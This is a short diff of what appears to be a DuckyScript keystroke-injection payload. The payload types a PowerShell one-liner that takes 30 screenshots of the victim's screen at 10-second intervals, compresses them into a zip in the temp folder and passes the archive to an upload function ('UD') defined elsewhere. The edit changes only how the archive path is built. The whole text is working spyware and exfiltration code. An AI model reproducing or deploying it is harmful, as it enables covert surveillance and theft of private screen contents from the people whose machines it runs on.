@@ -19,6 +19,6 @@ STRING  $o){rm $o -Recurse -Force};mkdir $o|Out-Null;for($i=1;$i -le
 STRING  30;$i++){$b=[Windows.Forms.Screen]::PrimaryScreen.Bounds;$bmp=New-Object Drawing.Bitmap
 STRING  $b.Width,$b.Height;$g=[Drawing.Graphics]::FromImage($bmp);$g.CopyFromScreen(0,0,0,0,$b.Size);$
 STRING bmp.Save($o+'\'+$i+'.jpg');$bmp.Dispose();Start-Sleep
-STRING  10};Compress-Archive -Path ($o+'\*') -DestinationPath ($env:TEMP+'\cl.zip') -Force;UD
-STRING  $env:TEMP+'\cl.zip'"
+STRING  10};Compress-Archive -Path (Get-ChildItem ($o+'\*')|%{$_.FullName}) -DestinationPath
+STRING  ($env:TEMP+'\cl.zip') -Force;UD ($env:TEMP+'\cl.zip')"
 ENTER
